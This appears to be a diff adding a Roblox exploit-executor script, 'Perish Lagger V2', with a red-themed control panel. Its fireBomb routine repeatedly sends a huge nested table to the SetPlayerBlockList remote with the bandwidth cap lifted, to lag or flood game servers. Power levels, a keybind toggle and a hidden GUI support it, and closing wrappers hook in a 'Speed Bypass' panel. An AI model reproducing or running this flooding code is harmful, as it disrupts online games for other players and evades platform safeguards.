+ RedDeep = Color3.fromRGB(120, 0, 0),
+ RedSoft = Color3.fromRGB(255, 80, 80),
+ RedDark = Color3.fromRGB(60, 8, 8),
+ Text = Color3.fromRGB(255, 255, 255),
+ TextDim = Color3.fromRGB(200, 180, 180),
+ Stroke = Color3.fromRGB(255, 30, 30),
+ Dark = Color3.fromRGB(5, 0, 0),
+ Off = Color3.fromRGB(40, 10, 10),
+ White = Color3.fromRGB(255, 255, 255),
+ Gray = Color3.fromRGB(128, 128, 128),
+ Green = Color3.fromRGB(90, 255, 170),
+ Yellow = Color3.fromRGB(255, 220, 90),
+	}
+
+	local function corner(p, r)
+ local x = Instance.new("UICorner")
+ x.CornerRadius = UDim.new(0, r or 10)
+ x.Parent = p
+ return x
+	end
+	local function stroke(p, col, th, tr)
+ local s = Instance.new("UIStroke")
+ s.Color = col or C.Stroke
+ s.Thickness = th or 1.2
+ s.Transparency = tr or 0.35
+ s.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
+ s.Parent = p
+ return s
+	end
+	local function shineStroke(obj)
+ local s = stroke(obj, C.Red, 1.4, 0.3)
+ task.spawn(function()
+ local t = 0
+ while s and s.Parent do
+ local mf = s:FindFirstAncestorOfClass("Frame")
+ -- slow down when not on-screen heavy parent visible
+ if mainFrame and not mainFrame.Visible then
+ task.wait(0.6)
+ else
+ t = t + 0.05
+ s.Transparency = 0.2 + math.sin(t * 1.6) * 0.18
+ if math.sin(t * 0.8) > 0.7 then s.Color = C.White else s.Color = C.Red end
+ task.wait(0.06)
+ end
+ end
+ end)
+ return s
+	end
+	local function highlight(obj, col)
+ local g = Instance.new("UIGradient", obj)
+ g.Color = ColorSequence.new({
+ ColorSequenceKeypoint.new(0, col or C.Red),
+ ColorSequenceKeypoint.new(0.5, C.White),
+ ColorSequenceKeypoint.new(1, col or C.Red),
+ })
+ g.Rotation = 25
+ task.spawn(function()
+ while g and g.Parent do
+ if mainFrame and not mainFrame.Visible then
+ task.wait(0.6)
+ else
+ g.Offset = Vector2.new((tick() * 0.35) % 2 - 1, 0)
+ task.wait(0.06)
+ end
+ end
+ end)
+ return g
+	end
+	local function hoverLift(btn, base)
+ base = base or 0.15
+ btn.MouseEnter:Connect(function()
+ TweenService:Create(btn, TweenInfo.new(0.15), { BackgroundTransparency = math.max(0, base - 0.15) }):Play()
+ end)
+ btn.MouseLeave:Connect(function()
+ TweenService:Create(btn, TweenInfo.new(0.15), { BackgroundTransparency = base }):Play()
+ end)
+ btn.MouseButton1Down:Connect(function()
+ TweenService:Create(btn, TweenInfo.new(0.08), { Size = btn.Size - UDim2.new(0, 2, 0, 2) }):Play()
+ end)
+ btn.MouseButton1Up:Connect(function()
+ -- size restore handled by parent layout mostly
+ end)
+	end
+
+	local mainFrame -- forward
+	local savedPos = nil
+	local v2PanelScale = 70 -- declare early (tránh shadow / nil khi SaveConfig)
+	local function SaveConfig()
+ local data = {
+ Nivel = nivelActual,
+ Bloqueado = (_G.AcePerishV2Locked == true),
+ Locked = (_G.AcePerishV2Locked == true),
+ Key = keybind.Name,
+ Scale = math.clamp(tonumber(v2PanelScale) or tonumber(_G.AcePerishV2PanelScale) or 70, 1, 100),
+ PanelOpen = (_G.AcePerishV2PanelOpen == true),
+ }
+ -- Ưu tiên vị trí hiện tại; nếu panel đang ẩn vẫn giữ Pos đã lưu
+ if mainFrame and mainFrame.Parent and mainFrame.Visible then
+ local p = mainFrame.Position
+ data.Pos = { xs = p.X.Scale, xo = p.X.Offset, ys = p.Y.Scale, yo = p.Y.Offset }
+ _G.AcePerishV2PanelPosition = data.Pos
+ savedPos = data.Pos
+ elseif type(_G.AcePerishV2PanelPosition) == "table" then
+ data.Pos = _G.AcePerishV2PanelPosition
+ savedPos = data.Pos
+ elseif type(savedPos) == "table" then
+ data.Pos = savedPos
+ end
+ pcall(function() writefile(ConfigFile, HttpService:JSONEncode(data)) end)
+	end
+
+	local function LoadConfig()
+ pcall(function()
+ if not (isfile and isfile(ConfigFile)) then return end
+ local data = HttpService:JSONDecode(readfile(ConfigFile))
+ nivelActual = data.Nivel or "Low"
+ if data.Key and Enum.KeyCode[data.Key] then keybind = Enum.KeyCode[data.Key] end
+ if type(data.Pos) == "table" then
+ savedPos = data.Pos
+ _G.AcePerishV2PanelPosition = data.Pos
+ end
+ if data.Scale then
+ v2PanelScale = math.clamp(tonumber(data.Scale) or 70, 1, 100)
+ _G.AcePerishV2PanelScale = v2PanelScale
+ end
+ if data.Locked == true or data.Bloqueado == true then
+ _G.AcePerishV2Locked = true
+ end
+ if data.PanelOpen == true then
+ _G.AcePerishV2PanelOpen = true
+ end
+ end)
+	end
+	LoadConfig()
+
+	local cachedBomb, cachedPower = nil, nil
+	local function buildBomb(poder)
+ local mainT, spam = {}, {{}}
+ local z = spam[1]
+ for i = 1, 25 do local t = {}; table.insert(z, t); z = t end
+ local max = math.min(12000, (tonumber(poder) or 23) * 50)
+ for i = 1, max do table.insert(mainT, spam) end
+ return mainT
+	end
+	local function fireBomb()
+ if not cachedBomb or cachedPower ~= NIVELES[nivelActual].poder then
+ cachedPower = NIVELES[nivelActual].poder
+ cachedBomb = buildBomb(cachedPower)
+ end
+ pcall(function()
+ game:GetService("RobloxReplicatedStorage").SetPlayerBlockList:FireServer(cachedBomb)
+ end)
+	end
+
+	pcall(function()
+ for _, parent in ipairs({ CoreGui, PlayerGui }) do
+ local old = parent:FindFirstChild("Per1shccLaggerV2")
+ if old then old:Destroy() end
+ end
+	end)
+
+	local screenGui = Instance.new("ScreenGui")
+	screenGui.Name = "Per1shccLaggerV2"
+	screenGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+	screenGui.ResetOnSpawn = false
+	screenGui.IgnoreGuiInset = true
+	screenGui.DisplayOrder = 60
+	pcall(function() if syn and syn.protect_gui then syn.protect_gui(screenGui) end end)
+	local okP = pcall(function() screenGui.Parent = CoreGui end)
+	if not okP then screenGui.Parent = PlayerGui end
+
+	local W, H = 286, 178
+
+	mainFrame = Instance.new("Frame", screenGui)
+	mainFrame.Name = "MainFrame"
+	mainFrame.Size = UDim2.new(0, W, 0, H)
+	if savedPos then
+ mainFrame.Position = UDim2.new(
+ tonumber(savedPos.xs) or 0.14, tonumber(savedPos.xo) or 0,
+ tonumber(savedPos.ys) or 0.5, tonumber(savedPos.yo) or -H / 2
+ )
+	else
+ mainFrame.Position = UDim2.new(0.14, 0, 0.5, -H / 2)
+	end
+	mainFrame.BackgroundColor3 = C.BG
+	mainFrame.BackgroundTransparency = 0.08
+	mainFrame.BorderSizePixel = 0
+	mainFrame.ClipsDescendants = true
+	mainFrame.Active = true
+	mainFrame.Visible = false -- mở từ menu như V1
+
+	-- Scale V2 panel (dùng v2PanelScale đã LoadConfig)
+	v2PanelScale = math.clamp(tonumber(v2PanelScale) or tonumber(_G.AcePerishV2PanelScale) or 70, 1, 100)
+	local uiScale = Instance.new("UIScale")
+	uiScale.Name = "V2PanelScale"
+	uiScale.Scale = v2PanelScale / 100
+	uiScale.Parent = mainFrame
+	_G.AcePerishV2PanelScale = v2PanelScale
+	_G.AceSetPerishV2PanelScale = function(v)
+ v = math.clamp(tonumber(v) or 70, 1, 100)
+ v2PanelScale = v
+ _G.AcePerishV2PanelScale = v
+ uiScale.Scale = v / 100
+ pcall(SaveConfig)
+	end
+
+	corner(mainFrame, 16)
+
+	-- BACKGROUND IMAGE + TINT (full)
+	local bgImg = Instance.new("ImageLabel", mainFrame)
+	bgImg.Size = UDim2.new(1, 0, 1, 0)
+	bgImg.BackgroundTransparency = 1
+	bgImg.Image = "rbxassetid://77503307528071"
+	bgImg.ScaleType = Enum.ScaleType.Crop
+	bgImg.ImageTransparency = 0.2
+	bgImg.ZIndex = 0
+	corner(bgImg, 16)
+
+	local bgTint = Instance.new("Frame", mainFrame)
+	bgTint.Size = UDim2.new(1, 0, 1, 0)
+	bgTint.BackgroundColor3 = C.Dark
+	bgTint.BackgroundTransparency = 0.35
+	bgTint.BorderSizePixel = 0
+	bgTint.ZIndex = 0
+	corner(bgTint, 16)
+	local tintGrad = Instance.new("UIGradient", bgTint)
+	tintGrad.Rotation = 120
+	tintGrad.Color = ColorSequence.new({
+ ColorSequenceKeypoint.new(0, C.RedDeep),
+ ColorSequenceKeypoint.new(0.55, C.BG),
+ ColorSequenceKeypoint.new(1, C.Red),
+	})
+	tintGrad.Transparency = NumberSequence.new({
+ NumberSequenceKeypoint.new(0, 0.35),
+ NumberSequenceKeypoint.new(0.5, 0.75),
+ NumberSequenceKeypoint.new(1, 0.4),
+	})
+	task.spawn(function()
+ while tintGrad and tintGrad.Parent do
+ tintGrad.Rotation = (tintGrad.Rotation + 0.4) % 360
+ task.wait(0.05)
+ end
+	end)
+
+	shineStroke(mainFrame)
+
+	-- PARTICLES (full)
+	local particles = {}
+	for i = 1, 26 do
+ local p = Instance.new("Frame", mainFrame)
+ p.BorderSizePixel = 0
+ p.BackgroundColor3 = (i % 3 == 0) and C.White or C.RedSoft
+ local s = 1 + math.random() * 2
+ p.Size = UDim2.new(0, s, 0, s)
+ p.Position = UDim2.new(math.random(), 0, math.random(), 0)
+ p.BackgroundTransparency = 0.25 + math.random() * 0.5
+ p.ZIndex = 1
+ corner(p, 99)
+ table.insert(particles, {
+ frame = p,
+ base = p.BackgroundTransparency,
+ timer = 1.5 + math.random() * 2.5,
+ elapsed = 0,
+ })
+	end
+	task.spawn(function()
+ while mainFrame and mainFrame.Parent do
+ if not mainFrame.Visible then
+ task.wait(0.5)
+ else
+ for _, d in ipairs(particles) do
+ local fr = d.frame
+ if fr and fr.Parent then
+ d.elapsed = d.elapsed + 0.1
+ fr.Position = fr.Position + UDim2.new(0, 0, 0, -0.25)
+ if fr.Position.Y.Scale < 0 then
+ fr.Position = UDim2.new(math.random(), 0, 1, 0)
+ end
+ if d.elapsed >= d.timer then
+ d.elapsed = 0
+ d.timer = 1.5 + math.random() * 2.5
+ TweenService:Create(fr, TweenInfo.new(0.5), { BackgroundTransparency = 1 }):Play()
+ task.delay(0.2, function()
+ if not d.frame or not d.frame.Parent then return end
+ d.frame.Position = UDim2.new(math.random(), 0, math.random(), 0)
+ local ns = 1 + math.random() * 2
+ d.frame.Size = UDim2.new(0, ns, 0, ns)
+ TweenService:Create(d.frame, TweenInfo.new(0.5), { BackgroundTransparency = d.base }):Play()
+ end)
+ end
+ end
+ end
+ task.wait(0.1)
+ end -- else/if
+ end -- while
+	end) -- particle task.spawn
+
+	-- HEADER
+	local header = Instance.new("Frame", mainFrame)
+	header.Size = UDim2.new(1, 0, 0, 48)
+	header.BackgroundTransparency = 1
+	header.ZIndex = 3
+
+	local av = Instance.new("ImageLabel", header)
+	av.Size = UDim2.new(0, 30, 0, 30)
+	av.Position = UDim2.new(0, 12, 0, 9)
+	av.BackgroundColor3 = C.RedDeep
+	av.Image = "rbxthumb://type=AvatarHeadShot&id=" .. LP.UserId .. "&w=150&h=150"
+	av.ScaleType = Enum.ScaleType.Crop
+	av.ZIndex = 3
+	corner(av, 9)
+	stroke(av, C.Red, 1, 0.4)
+
+	local title = Instance.new("TextLabel", header)
+	title.BackgroundTransparency = 1
+	title.Position = UDim2.new(0, 50, 0, 8)
+	title.Size = UDim2.new(0, 150, 0, 19)
+	title.Font = Enum.Font.GothamBlack
+	title.Text = "ZenonetopUser V2"
+	title.TextColor3 = C.White
+	title.TextSize = 18
+	title.TextXAlignment = Enum.TextXAlignment.Left
+	title.ZIndex = 3
+	highlight(title, C.Red)
+
+	local subtitle = Instance.new("TextLabel", header)
+	subtitle.BackgroundTransparency = 1
+	subtitle.Position = UDim2.new(0, 50, 0, 26)
+	subtitle.Size = UDim2.new(0, 170, 0, 12)
+	subtitle.Font = Enum.Font.GothamBold
+	subtitle.Text = "ZenonetopUser module"
+	subtitle.TextColor3 = C.TextDim
+	subtitle.TextSize = 10
+	subtitle.TextXAlignment = Enum.TextXAlignment.Left
+	subtitle.ZIndex = 3
+
+	-- LOCK / UNLOCK (bên phải, giống Ping Lagger)
+	local v2Locked = false
+	local lockBtn = Instance.new("TextButton", header)
+	lockBtn.Name = "LockBtn"
+	lockBtn.Size = UDim2.new(0, 52, 0, 22)
+	lockBtn.Position = UDim2.new(1, -64, 0.5, -11)
+	lockBtn.BackgroundColor3 = Color3.fromRGB(25, 25, 28)
+	lockBtn.BorderSizePixel = 0
+	lockBtn.Text = "LOCK"
+	lockBtn.TextColor3 = C.TextDim
+	lockBtn.Font = Enum.Font.GothamBold
+	lockBtn.TextSize = 9
+	lockBtn.AutoButtonColor = false
+	lockBtn.ZIndex = 10
+	corner(lockBtn, 6)
+	stroke(lockBtn, C.Red, 1, 0.55)
+	local function setV2Locked(on)
+ v2Locked = on and true or false
+ lockBtn.Text = v2Locked and "UNLOCK" or "LOCK"
+ lockBtn.BackgroundColor3 = v2Locked and Color3.fromRGB(80, 30, 30) or Color3.fromRGB(25, 25, 28)
+ lockBtn.TextColor3 = v2Locked and C.White or C.TextDim
+	end
+	lockBtn.MouseButton1Click:Connect(function()
+ setV2Locked(not v2Locked)
+ _G.AcePerishV2Locked = v2Locked
+ pcall(SaveConfig)
+	end)
+	_G.AceIsPerishV2Locked = function()
+ return v2Locked == true
+	end
+	_G.AceSetPerishV2Locked = function(on)
+ setV2Locked(on)
+ _G.AcePerishV2Locked = v2Locked
+ pcall(SaveConfig)
+	end
+
+	local sep = Instance.new("Frame", mainFrame)
+	sep.Size = UDim2.new(1, -28, 0, 1)
+	sep.Position = UDim2.new(0, 14, 0, 48)
+	sep.BorderSizePixel = 0
+	sep.BackgroundColor3 = C.Red
+	sep.ZIndex = 3
+	local sepG = Instance.new("UIGradient", sep)
+	sepG.Color = ColorSequence.new({
+ ColorSequenceKeypoint.new(0, C.Red),
+ ColorSequenceKeypoint.new(0.5, C.White),
+ ColorSequenceKeypoint.new(1, C.Red),
+	})
+	sepG.Transparency = NumberSequence.new({
+ NumberSequenceKeypoint.new(0, 1),
+ NumberSequenceKeypoint.new(0.5, 0.05),
+ NumberSequenceKeypoint.new(1, 1),
+	})
+	task.spawn(function()
+ while sepG and sepG.Parent do
+ if mainFrame and not mainFrame.Visible then
+ task.wait(0.5)
+ else
+ sepG.Offset = Vector2.new((tick() * 0.4) % 2 - 1, 0)
+ task.wait(0.05)
+ end
+ end
+	end)
+
+	-- ROW LAGGER + TOGGLE
+	local row = Instance.new("Frame", mainFrame)
+	row.Position = UDim2.new(0, 12, 0, 58)
+	row.Size = UDim2.new(1, -24, 0, 34)
+	row.BackgroundColor3 = C.Row
+	row.BackgroundTransparency = 0.25
+	row.BorderSizePixel = 0
+	row.ZIndex = 2
+	corner(row, 10)
+	stroke(row, C.Red, 1, 0.6)
+
+	local textLagger = Instance.new("TextLabel", row)
+	textLagger.BackgroundTransparency = 1
+	textLagger.Position = UDim2.new(0, 12, 0, 0)
+	textLagger.Size = UDim2.new(0, 110, 1, 0)
+	textLagger.Font = Enum.Font.GothamBlack
+	textLagger.Text = "LAGGER"
+	textLagger.TextColor3 = C.Text
+	textLagger.TextSize = 13
+	textLagger.TextXAlignment = Enum.TextXAlignment.Left
+	textLagger.ZIndex = 3
+
+	local powerLabel = Instance.new("TextLabel", row)
+	powerLabel.BackgroundTransparency = 1
+	powerLabel.Position = UDim2.new(0, 12, 0, 0)
+	powerLabel.Size = UDim2.new(1, -100, 1, 0)
+	powerLabel.Font = Enum.Font.GothamBold
+	powerLabel.Text = "POWER 23"
+	powerLabel.TextColor3 = C.TextDim
+	powerLabel.TextSize = 9
+	powerLabel.TextXAlignment = Enum.TextXAlignment.Right
+	powerLabel.ZIndex = 3
+
+	local toggleContainer = Instance.new("Frame", row)
+	toggleContainer.BackgroundColor3 = C.Off
+	toggleContainer.Position = UDim2.new(1, -78, 0.5, -11)
+	toggleContainer.Size = UDim2.new(0, 68, 0, 22)
+	toggleContainer.BorderSizePixel = 0
+	toggleContainer.ZIndex = 3
+	corner(toggleContainer, 99)
+	stroke(toggleContainer, C.Red, 1, 0.5)
+
+	local toggleBall = Instance.new("Frame", toggleContainer)
+	toggleBall.BackgroundColor3 = C.RedSoft
+	toggleBall.Size = UDim2.new(0, 18, 0, 18)
+	toggleBall.Position = UDim2.new(0, 2, 0.5, -9)
+	toggleBall.BorderSizePixel = 0
+	toggleBall.ZIndex = 4
+	corner(toggleBall, 99)
+
+	local toggleClick = Instance.new("TextButton", toggleContainer)
+	toggleClick.BackgroundTransparency = 1
+	toggleClick.Size = UDim2.new(1, 0, 1, 0)
+	toggleClick.ZIndex = 5
+	toggleClick.Font = Enum.Font.GothamBlack
+	toggleClick.Text = "OFF"
+	toggleClick.TextSize = 9
+	toggleClick.TextColor3 = C.Red
+	toggleClick.AutoButtonColor = false
+
+	-- LEVEL BAR
+	local levelBar = Instance.new("Frame", mainFrame)
+	levelBar.Position = UDim2.new(0, 12, 0, 98)
+	levelBar.Size = UDim2.new(1, -24, 0, 30)
+	levelBar.BackgroundColor3 = C.Row
+	levelBar.BackgroundTransparency = 0.3
+	levelBar.BorderSizePixel = 0
+	levelBar.ZIndex = 2
+	corner(levelBar, 10)
+	stroke(levelBar, C.Red, 1, 0.6)
+
+	local pad = Instance.new("UIPadding", levelBar)
+	pad.PaddingLeft = UDim.new(0, 4)
+	pad.PaddingRight = UDim.new(0, 4)
+	pad.PaddingTop = UDim.new(0, 4)
+	pad.PaddingBottom = UDim.new(0, 4)
+	local grid = Instance.new("UIListLayout", levelBar)
+	grid.FillDirection = Enum.FillDirection.Horizontal
+	grid.Padding = UDim.new(0, 4)
+	grid.HorizontalAlignment = Enum.HorizontalAlignment.Center
+
+	local btns, strokes = {}, {}
+	for _, name in ipairs(ORDER) do
+ local b = Instance.new("TextButton", levelBar)
+ b.Size = UDim2.new(0.25, -4, 1, 0)
+ b.BackgroundColor3 = C.Card
+ b.BackgroundTransparency = 0.15
+ b.Font = Enum.Font.GothamBlack
+ b.Text = name:upper()
+ b.TextSize = 10
+ b.TextColor3 = C.TextDim
+ b.AutoButtonColor = false
+ b.BorderSizePixel = 0
+ b.ZIndex = 3
+ corner(b, 8)
+ hoverLift(b)
+ btns[name] = b
+ strokes[name] = stroke(b, C.Red, 1, 0.6)
+	end
+
+	-- FOOTER: chỉ KEY (không ms)
+	local footer = Instance.new("Frame", mainFrame)
+	footer.Position = UDim2.new(0, 12, 1, -42)
+	footer.Size = UDim2.new(1, -24, 0, 30)
+	footer.BackgroundColor3 = C.Row
+	footer.BackgroundTransparency = 0.3
+	footer.BorderSizePixel = 0
+	footer.ZIndex = 2
+	corner(footer, 10)
+	stroke(footer, C.Red, 1, 0.6)
+
+	local keybindButton = Instance.new("TextButton", footer)
+	keybindButton.Position = UDim2.new(0, 6, 0.5, -10)
+	keybindButton.Size = UDim2.new(1, -12, 0, 20)
+	keybindButton.BackgroundColor3 = C.Card
+	keybindButton.BackgroundTransparency = 0.15
+	keybindButton.Font = Enum.Font.GothamBold
+	keybindButton.Text = "KEY: M"
+	keybindButton.TextColor3 = C.TextDim
+	keybindButton.TextSize = 11
+	keybindButton.AutoButtonColor = false
+	keybindButton.ZIndex = 3
+	corner(keybindButton, 7)
+	stroke(keybindButton, C.Red, 1, 0.55)
+	hoverLift(keybindButton)
+
+	local tryhardText = Instance.new("TextLabel", mainFrame)
+	tryhardText.BackgroundTransparency = 1
+	tryhardText.Position = UDim2.new(0, 14, 0, 131)
+	tryhardText.Size = UDim2.new(1, -28, 0, 12)
+	tryhardText.Font = Enum.Font.GothamBold
+	tryhardText.Text = "only for tryhards"
+	tryhardText.TextColor3 = C.RedSoft
+	tryhardText.TextSize = 9
+	tryhardText.TextXAlignment = Enum.TextXAlignment.Center
+	tryhardText.ZIndex = 3
+	tryhardText.Visible = false
+
+	local levelColors = { Low = C.Green, Mid = C.Yellow, High = C.Red, Ultra = C.White }
+
+	local function actualizarBotonesNivel()
+ for _, name in ipairs(ORDER) do
+ local b, s = btns[name], strokes[name]
+ if name == nivelActual then
+ TweenService:Create(b, TweenInfo.new(0.18), {
+ BackgroundColor3 = levelColors[name],
+ BackgroundTransparency = 0.05,
+ }):Play()
+ b.TextColor3 = (name == "Ultra") and C.Dark or C.Text
+ s.Color = levelColors[name]
+ s.Transparency = 0.1
+ else
+ TweenService:Create(b, TweenInfo.new(0.18), {
+ BackgroundColor3 = C.Card,
+ BackgroundTransparency = 0.15,
+ }):Play()
+ b.TextColor3 = C.TextDim
+ s.Color = C.Red
+ s.Transparency = 0.6
+ end
+ end
+ tryhardText.Visible = (nivelActual == "Ultra")
+ powerLabel.Text = "POWER " .. NIVELES[nivelActual].poder
+ cachedBomb = nil
+	end
+
+	local function actualizarKeybindButton()
+ keybindButton.Text = "KEY: " .. tostring(keybind.Name):gsub("Button", "")
+	end
+
+	local function setLaggerOn(on)
+ on = on and true or false
+ laggerActive = on
+ if laggerActive then
+ pcall(function()
+ if setVisLaggerEnabled then setVisLaggerEnabled(false) end
+ if _G.AceSetVisLaggerEnabled then _G.AceSetVisLaggerEnabled(false) end
+ end)
+ end
+ TweenService:Create(toggleBall, TweenInfo.new(0.2, Enum.EasingStyle.Back, Enum.EasingDirection.Out), {
+ Position = laggerActive and UDim2.new(1, -20, 0.5, -9) or UDim2.new(0, 2, 0.5, -9),
+ BackgroundColor3 = laggerActive and C.White or C.RedSoft,
+ }):Play()
+ TweenService:Create(toggleContainer, TweenInfo.new(0.2), {
+ BackgroundColor3 = laggerActive and C.RedDeep or C.Off,
+ }):Play()
+ toggleClick.Text = laggerActive and "ON" or "OFF"
+ toggleClick.TextColor3 = laggerActive and C.Green or C.Red
+
+ if laggerActive then
+ if lagThread then pcall(task.cancel, lagThread) end
+ lagThread = task.spawn(function()
+ pcall(function() game:GetService("NetworkClient"):SetOutgoingKBPSLimit(math.huge) end)
+ while laggerActive do
+ fireBomb()
+ task.wait(0.18)
+ end
+ pcall(function() game:GetService("NetworkClient"):SetOutgoingKBPSLimit(0) end)
+ end)
+ else
+ if lagThread then pcall(task.cancel, lagThread); lagThread = nil end
+ pcall(function() game:GetService("NetworkClient"):SetOutgoingKBPSLimit(0) end)
+ end
+	end
+
+	local function toggleLagger()
+ setLaggerOn(not laggerActive)
+	end
+
+	_G.AceSetPerishV2Lagger = setLaggerOn
+	_G.AceTogglePerishV2Lagger = toggleLagger
+	_G.AcePerishV2LaggerActive = function() return laggerActive end
+
+	toggleClick.MouseButton1Click:Connect(toggleLagger)
+	for _, name in ipairs(ORDER) do
+ btns[name].MouseButton1Click:Connect(function()
+ nivelActual = name
+ actualizarBotonesNivel()
+ SaveConfig()
+ end)
+	end
+	keybindButton.MouseButton1Click:Connect(function()
+ if listeningForInput then return end
+ listeningForInput = true
+ keybindButton.Text = "PRESS..."
+ keybindButton.BackgroundColor3 = C.Red
+ keybindButton.TextColor3 = C.Text
+	end)
+
+	actualizarKeybindButton()
+ actualizarBotonesNivel()
+
+	UserInputService.InputBegan:Connect(function(input, gp)
+ if gp then return end
+ if listeningForInput then
+ if input.KeyCode ~= Enum.KeyCode.Unknown then
+ keybind = input.KeyCode
+ listeningForInput = false
+ actualizarKeybindButton()
+ keybindButton.BackgroundColor3 = C.Card
+ keybindButton.TextColor3 = C.TextDim
+ SaveConfig()
+ end
+ return
+ end
+ if input.KeyCode == keybind then
+ toggleLagger()
+ end
+	end)
+
+	-- DRAG + save pos (khóa khi LOCK)
+	local isDragging, dragStart, startPos = false, nil, nil
+	_G.AceCancelVisLaggerDrag = function(force)
+ isDragging = false
+ if force then
+ setV2Locked(true)
+ end
+	end
+	header.InputBegan:Connect(function(input)
+ if v2Locked then return end
+ if input.UserInputType == Enum.UserInputType.MouseButton1
+ or input.UserInputType == Enum.UserInputType.Touch then
+ -- không bắt đầu drag khi bấm nút LOCK
+ local pos = input.Position
+ local abs = lockBtn.AbsolutePosition
+ local asz = lockBtn.AbsoluteSize
+ if pos.X >= abs.X and pos.X <= abs.X + asz.X and pos.Y >= abs.Y and pos.Y <= abs.Y + asz.Y then
+ return
+ end
+ isDragging = true
+ dragStart = input.Position
+ startPos = mainFrame.Position
+ end
+	end)
+	UserInputService.InputChanged:Connect(function(input)
+ if v2Locked or not isDragging then return end
+ if input.UserInputType == Enum.UserInputType.MouseMovement
+ or input.UserInputType == Enum.UserInputType.Touch then
+ local delta = input.Position - dragStart
+ mainFrame.Position = UDim2.new(
+ startPos.X.Scale, startPos.X.Offset + delta.X,
+ startPos.Y.Scale, startPos.Y.Offset + delta.Y
+ )
+ end
+	end)
+	UserInputService.InputEnded:Connect(function(input)
+ if input.UserInputType == Enum.UserInputType.MouseButton1
+ or input.UserInputType == Enum.UserInputType.Touch then
+ if isDragging then
+ isDragging = false
+ if mainFrame then
+ local p = mainFrame.Position
+ local pos = { xs = p.X.Scale, xo = p.X.Offset, ys = p.Y.Scale, yo = p.Y.Offset }
+ _G.AcePerishV2PanelPosition = pos
+ savedPos = pos
+ end
+ pcall(SaveConfig)
+ end
+ end
+	end)
+
+	-- No auto-open: size full sẵn, Visible = false đến khi mở từ menu
+	mainFrame.Size = UDim2.new(0, W, 0, H)
+
+	
+	-- Lưu vị trí panel (giống V1)
+	local function saveV2PanelPos()
+ if mainFrame and mainFrame.Parent then
+ local p = mainFrame.Position
+ local pos = { xs = p.X.Scale, xo = p.X.Offset, ys = p.Y.Scale, yo = p.Y.Offset }
+ _G.AcePerishV2PanelPosition = pos
+ savedPos = pos
+ return pos
+ end
+ return _G.AcePerishV2PanelPosition or savedPos
+	end
+
+	local function restoreV2PanelPos()
+ local sp = _G.AcePerishV2PanelPosition or savedPos
+ if type(sp) == "table" and mainFrame then
+ mainFrame.Position = UDim2.new(
+ tonumber(sp.xs) or 0.14, tonumber(sp.xo) or 0,
+ tonumber(sp.ys) or 0.5, tonumber(sp.yo) or -H / 2
+ )
+ return true
+ end
+ return false
+	end
+
+	-- Đóng/mở panel: LUÔN giữ vị trí + trạng thái LOCK (không reset)
+	local function setV2PanelVisible(on, skipSave)
+ on = on and true or false
+ if not on then
+ -- Lưu vị trí hiện tại trước khi ẩn (kể cả đang LOCK)
+ saveV2PanelPos()
+ _G.AcePerishV2Locked = v2Locked == true
+ if not skipSave then
+ pcall(SaveConfig)
+ end
+ if mainFrame then mainFrame.Visible = false end
+ _G.AcePerishV2PanelOpen = false
+ -- KHÔNG OFF lagger, KHÔNG đổi lock
+ return
+ end
+ -- Open lại: restore đúng vị trí đã lưu
+ restoreV2PanelPos()
+ if mainFrame then
+ mainFrame.Size = UDim2.new(0, W, 0, H)
+ mainFrame.Visible = true
+ end
+ -- restore lock state
+ if _G.AcePerishV2Locked == true then
+ setV2Locked(true)
+ end
+ _G.AcePerishV2PanelOpen = true
+ if not skipSave then
+ pcall(SaveConfig)
+ end
+	end
+	_G.AceSetPerishV2PanelVisible = setV2PanelVisible
+	_G.AceTogglePerishV2Panel = function()
+ setV2PanelVisible(not (mainFrame and mainFrame.Visible))
+	end
+	_G.AceSavePerishV2PanelPos = saveV2PanelPos
+
+	-- Trạng thái ban đầu: ẩn panel, giữ pos đã load
+	mainFrame.Visible = false
+	_G.AcePerishV2PanelOpen = false
+	restoreV2PanelPos()
+	if _G.AcePerishV2Locked == true then
+ setV2Locked(true)
+	end
+
+print("[Vis] Perish Lagger V2 FULL GUI loaded (menu toggle, pos persist like V1)")
+
+end)
+
+-- ============================================================
+-- WRAPPERS: Settings → ZENONETOP Lagger V2 (Perish) + Speed Bypass
+-- ============================================================
+do
+	function _G.ZenonetopSetLaggerPanel(on)
+ on = on and true or false
+ if type(St) == "table" then St.showLaggerPanel = on end
+ pcall(function()
+ if _G.AceSetPerishV2PanelVisible then
+ _G.AceSetPerishV2PanelVisible(on)
+ else
+ _G.AcePerishV2PanelOpen = on
+ end
+ end)
+ pcall(function() if saveCfg then saveCfg() end end)
+	end
+
+	function _G.ZenonetopSetLaggerLock(on)
+ on = on and true or false
+ if type(St) == "table" then St.laggerPanelLock = on end
+ pcall(function() if _G.AceSetPerishV2Lock then _G.AceSetPerishV2Lock(on) end end)
+ pcall(function() if saveCfg then saveCfg() end end)
+	end
+
+	function _G.ZenonetopSetSpeedBypassPanel(on)
+ on = on and true or false
+ if type(St) == "table" then
+ St.showSpeedBypassPanel = on
+ end
+ local function forceGui(on2)
+ pcall(function()
+ local parents = {}
+ pcall(function() table.insert(parents, gethui and gethui()) end)
+ table.insert(parents, game:GetService("CoreGui"))
+ local lp = game:GetService("Players").LocalPlayer
+ if lp then table.insert(parents, lp:FindFirstChild("PlayerGui")) end
+ local gui = nil
+ for _, p in ipairs(parents) do
+ if p then
+ gui = p:FindFirstChild("ZenonetopBypassGui")
+ if gui then break end
+ end
+ end
+ if not gui then return end
+ gui.Enabled = true
+ gui.DisplayOrder = 250
+ local main = gui:FindFirstChild("MainFrame")
+ local mini = gui:FindFirstChild("Mini") or gui:FindFirstChild("MiniFrame")
+ if on2 then
+ if main then main.Visible = true end
+ if mini then mini.Visible = false end
+ _G.AceVisBypassPanelOpen = true
+ else
+ -- save pos before hide
+ if main and main.Visible then
+ _G.AceVisBypassPanelPosition = {
+ xs = main.Position.X.Scale, xo = main.Position.X.Offset,
+ ys = main.Position.Y.Scale, yo = main.Position.Y.Offset,
+ }
+ if type(St) == "table" then
+ St._sbPanelPos = {
+ main.Position.X.Scale, main.Position.X.Offset,
+ main.Position.Y.Scale, main.Position.Y.Offset,
+ }
+ end
+ end
+ if main then main.Visible = false end
+ if mini then mini.Visible = false end
+ _G.AceVisBypassPanelOpen = false
+ end
+ end)
+ end
+ local api = _G.AceSetVisBypassPanelVisible
+ if type(api) == "function" then
+ local ok, err = pcall(api, on)
+ if not ok then warn("[ZENONETOP] SpeedBypass panel:", err) end
+ else
+ -- API chưa sẵn: đợi tối đa 1s (không 5s)
